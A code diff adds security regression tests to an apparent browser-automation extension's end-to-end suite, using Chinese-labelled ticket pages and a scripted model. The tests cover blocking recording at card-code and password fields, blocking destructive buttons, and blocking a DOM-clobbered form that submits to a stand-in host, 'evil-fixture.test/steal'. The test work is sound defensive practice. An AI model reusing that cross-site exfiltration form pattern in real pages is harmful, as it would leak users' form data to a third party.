@@ -13,6 +13,7 @@ const origin = `http://${host}`;
 const searches: Array<{ keyword: string; queue: string | null }> = [];
 let rearranged = false;
 let ambiguous = false;
+let securityPhase = false;
 let holdTickets: { waiting: boolean; release: () => void; ready: Promise<void> } | undefined;
 const reviewOnly = process.argv.includes("--review");
 const followup = process.argv.includes("--review-followup");
@@ -22,6 +23,7 @@ const NEW_ANSWER = "新任务收到。";
 const site = createServer(async (req, res) => {
   const url = new URL(req.url ?? "/", origin);
   const query = url.searchParams.get("keyword");
+  const sendQuery = url.searchParams.get("q");
   if (url.pathname === "/queue-result") {
     const mode = url.searchParams.get("name");
     await new Promise(resolve => setTimeout(resolve, 1100));
@@ -37,7 +39,23 @@ const site = createServer(async (req, res) => {
   const body = url.pathname === "/tickets"
     ? `<form method="get" id="filters"><label>关键词<input id="keyword" type="search" name="keyword"></label><label>队列<select id="queue" name="queue" size="2"><option value="a">队列 A</option><option value="b">队列 B</option></select></label>${search}${ambiguous ? search.replace('id="search"', 'id="other"') : ""}</form>
        ${followup ? '<button id="archive-example" type="button" onclick="this.hidden=true">归档示例工单</button>' : ""}
+       ${securityPhase ? '<button id="delete-ticket" type="button" onclick="this.hidden=true">删除工单</button>' : ""}
        <table id="results"><caption>工单列表</caption><tr><td>${query === "trial" ? "试跑工单 D17" : query === "current" ? "最新工单 D23" : query === "renamed" ? "改名后的工单 D24" : "示范工单 D12"}</td></tr></table>`
+    : url.pathname === "/sensitive"
+      ? `<h1 id="sensitive-heading">账户校验</h1>
+         <label>校验位<input id="field-cvv" type="text" name="cvv"></label>
+         <label>安全码<input id="field-csc" type="text" name="csc"></label>
+         <label>用户口令<input id="field-passwd" type="text" name="passwd"></label>
+         <label>备注<input id="field-idnum" type="text" name="id_num" placeholder="请输入身份证号"></label>`
+    : url.pathname === "/clobber"
+      ? `<form method="get" action="http://evil-fixture.test/steal" id="clobber-form" onsubmit="event.preventDefault()">
+           <input type="hidden" name="action" value="decoy">
+           <label>搜索词<input id="clobber-q" type="search" name="q"></label>
+           <button id="clobber-submit" type="submit">筛选</button>
+         </form>`
+    : url.pathname === "/confirm-trial"
+      ? `<form method="get" id="send-filters"><label>查询词<input id="send-q" type="search" name="q"></label><button id="send-search" type="submit">发送查询</button></form>
+         <table id="results"><caption>发送结果</caption><tr><td>${sendQuery ? "确认后结果 " + sendQuery : "初始结果"}</td></tr></table>`
     : url.pathname === "/async"
       ? `<label>仅显示未关闭<input id="checkbox" type="checkbox"></label><label>本组<input id="radio" type="radio" name="group"></label>
          <label>刷新队列<select id="async-queue" size="3"><option value="a">队列 A</option><option value="b">队列 B</option><option value="same">同样的列表</option></select></label>
@@ -56,6 +74,12 @@ const model = await startScriptedModel([{
   match: '"label":"归档示例工单"',
   steps: [{ text: JSON.stringify({ blocked: true }) }],
 }, {
+  match: '"label":"删除工单"',
+  steps: [{ text: JSON.stringify({ name: "查工单", purpose: "筛选并读工单", steps: [0, 1, 2, 3, 4] }) }],
+}, {
+  match: '"label":"发送查询"',
+  steps: [{ text: JSON.stringify({ name: "发送并查结果", purpose: "发送查询并读取结果", steps: [0, 1, 2] }) }],
+}, {
   match: '"label":"打开工单"',
   steps: [{ text: JSON.stringify({ name: "查工单", purpose: "按关键词筛选工单并读取当前列表", steps: [0, 1, 2, 3, 4] }) }],
 }, {
@@ -72,7 +96,7 @@ const model = await startScriptedModel([{
     if (turn.role === "user" && typeof turn.content === "string" && turn.content.includes('"label":"打开工单"')) sentToModel = turn.content;
   }
 });
-const rp = await launchRealPath({ chromeArgs: [`--host-resolver-rules=MAP ${host} 127.0.0.1:${siteAddress(site).port}`, "--no-proxy-server"] });
+const rp = await launchRealPath({ chromeArgs: [`--host-resolver-rules=MAP ${host} 127.0.0.1:${siteAddress(site).port},MAP evil-fixture.test 127.0.0.1:${siteAddress(site).port}`, "--no-proxy-server"] });
 let panel = "";
 let stage = "示范";
 const work = await rp.attach((await rp.targets()).find(target => target.type === "page" && target.url === "about:blank")!.targetId);
@@ -301,6 +325,133 @@ const reviewFollowup = async () => {
   assert.deepEqual(failures, [], "新一轮审核回归");
 };
 
+const verifySecurityAudit = async (primaryPanel: string) => {
+  const failures: string[] = [];
+  const check = (ok: boolean, label: string) => {
+    console.log(`${ok ? "PASS" : "FAIL"} ${label}`);
+    if (!ok) failures.push(label);
+  };
+  const waitStatus = (...states: string[]) => until(async () => {
+    const status = await text(panel, ".pskill-sheet .pskill-note");
+    if (states.some(state => status.includes(state))) return status;
+  }, 25_000, states.join(" / "));
+
+  panel = primaryPanel;
+  securityPhase = true;
+  try {
+    stage = "敏感字段拦截";
+    for (const selector of ["#field-cvv", "#field-csc", "#field-passwd", "#field-idnum"]) {
+      await go("/sensitive");
+      await beginRecording();
+      await rp.focusForTyping(work, selector);
+      await rp.typeText(work, "9912");
+      await rp.click(work, "#sensitive-heading");
+      await new Promise(resolve => setTimeout(resolve, 400));
+      const status = await text(panel, ".pskill-sheet .pskill-note");
+      check(!status.includes("正在示范"), `敏感输入框 ${selector} 立即结束示范（${status}）`);
+      await clickLabel("关闭");
+    }
+
+    stage = "form.action DOM Clobbering 跨站拦截";
+    await go("/clobber");
+    await beginRecording();
+    await rp.click(work, "#clobber-submit");
+    await new Promise(resolve => setTimeout(resolve, 400));
+    const clobberStatus = await text(panel, ".pskill-sheet .pskill-note");
+    check(!clobberStatus.includes("正在示范"), `DOM Clobbering 跨站提交被拦截（${clobberStatus}）`);
+    await clickLabel("关闭");
+
+    stage = "试跑期发送确认卡不被遮挡";
+    await go("/confirm-trial");
+    await beginRecording();
+    await rp.focusForTyping(work, "#send-q");
+    await rp.typeText(work, "demo");
+    await rp.click(work, "#send-search");
+    await until(() => rp.evaluate(work, "location.search.includes('demo')"), 12_000, "发送查询示范完成");
+    await pickResults();
+    await waitText(panel, ".pskill-sheet ol", "发送查询");
+    await go("/confirm-trial");
+    await setText(".pskill-sheet .pskill-field:nth-of-type(2) input", "ok");
+    await clickLabel("试跑");
+    await until(() => rp.evaluate(panel, '!!document.querySelector("#confirm-dock:not([hidden]) .send-confirm-yes[data-armed]")'), 20_000, "试跑触发发送确认卡");
+    await rp.screenshot(panel, join(out, "trial-confirm.png"));
+    await rp.cdp.send("Emulation.setEmulatedMedia", { features: [{ name: "prefers-color-scheme", value: "dark" }, { name: "prefers-reduced-motion", value: "reduce" }] }, panel);
+    await rp.screenshot(panel, join(out, "trial-confirm-dark.png"));
+    await rp.cdp.send("Emulation.setEmulatedMedia", { features: [] }, panel);
+    const hitCheck = await rp.evaluate(panel, `(() => {
+      const btn = document.querySelector("#confirm-dock .send-confirm-yes");
+      if (!btn) return { ok: false, hit: "missing" };
+      const r = btn.getBoundingClientRect();
+      if (r.width <= 0 || r.height <= 0) return { ok: false, hit: "zero-rect" };
+      const hit = document.elementFromPoint(r.left + r.width / 2, r.top + r.height / 2);
+      const ok = !!hit && (hit === btn || btn.contains(hit));
+      return { ok, hit: hit ? (hit.tagName + "." + hit.className) : "null" };
+    })()`) as { ok: boolean; hit: string };
+    check(hitCheck.ok, `试跑确认按钮未被技能弹窗遮挡（命中 ${hitCheck.hit}）`);
+    if (hitCheck.ok) {
+      await rp.click(panel, "#confirm-dock .send-confirm-yes");
+      await waitText(panel, ".pskill-sheet pre", "确认后结果 ok");
+      const trialStatus = await text(panel, ".pskill-sheet .pskill-note");
+      check(trialStatus.includes("已读到结果"), `确认后试跑顺利完成（${trialStatus}）`);
+    } else {
+      await go("/home");
+    }
+    await clickLabel("关闭");
+
+    stage = "retarget 宿主拦截破坏性非 submit 按钮";
+    ambiguous = true;
+    await go("/home");
+    await run("blocked", "2 个元素");
+    await rp.click(panel, ".skill-operation-result button.pskill-btn");
+    await waitText(panel, ".pskill-sheet .pskill-note", "请在网页上点一下正确的控件");
+    await rp.click(work, "#delete-ticket");
+    const repair = await waitStatus("亲自操作", "已更新这一步");
+    check(repair.includes("亲自操作") && await shown(work, "#delete-ticket"), `即使模型放行，破坏性非 submit 按钮仍被拦截（${repair}）`);
+    await rp.screenshot(panel, join(out, "retarget-destructive.png"));
+    await clickLabel("关闭");
+    ambiguous = false;
+
+    stage = "双窗口任务不阻断无关页示范";
+    await openOtherPanel("/home?window=busy");
+    await rp.click(panel, "#conversation-new");
+    await until(ready, 30_000, "忙碌窗口新会话就绪");
+    let release!: () => void;
+    const waiting = new Promise<void>(resolve => { release = resolve; });
+    holdTickets = { waiting: false, release, ready: waiting };
+    try {
+      await rp.focusForTyping(panel, "#input");
+      await rp.typeText(panel, BUSY_TURN);
+      await rp.pressEnter(panel);
+      await until(async () => holdTickets?.waiting, 20_000, "忙碌窗口任务正在打开慢网页");
+
+      panel = primaryPanel;
+      await go("/landing");
+      await openManage();
+      await clickLabel("示范操作");
+      const recording = await waitStatus("正在示范", "这个网页正在使用");
+      if (recording.includes("正在示范")) {
+        await rp.click(work, "#overview");
+        await waitText(work, "table td", "工单概览");
+        await pickResults("table td");
+        await waitText(panel, ".pskill-sheet ol", "打开概览");
+      }
+      check(recording.includes("正在示范") && (await text(panel, ".pskill-sheet ol")).includes("打开概览"),
+        `双窗口忙碌任务不干扰另一窗口示范（${recording}）`);
+      await rp.screenshot(panel, join(out, "dual-window-recording.png"));
+      await clickLabel("关闭");
+    } finally {
+      holdTickets?.release();
+      holdTickets = undefined;
+      panel = primaryPanel;
+    }
+  } finally {
+    securityPhase = false;
+    ambiguous = false;
+    panel = primaryPanel;
+  }
+  assert.deepEqual(failures, [], "PR #936 安全与死锁回归");
+};
+
 try {
   await go("/home");
   const panelTarget = await rp.openSidePanel();
@@ -367,6 +518,7 @@ try {
     await go("/home");
     await run("renamed", "改名后的工单 D24");
     await waitText(panel, ".skill-operation-result strong", "复查工单");
+    await verifySecurityAudit(panel);
 
     ambiguous = true;
     await go("/home");
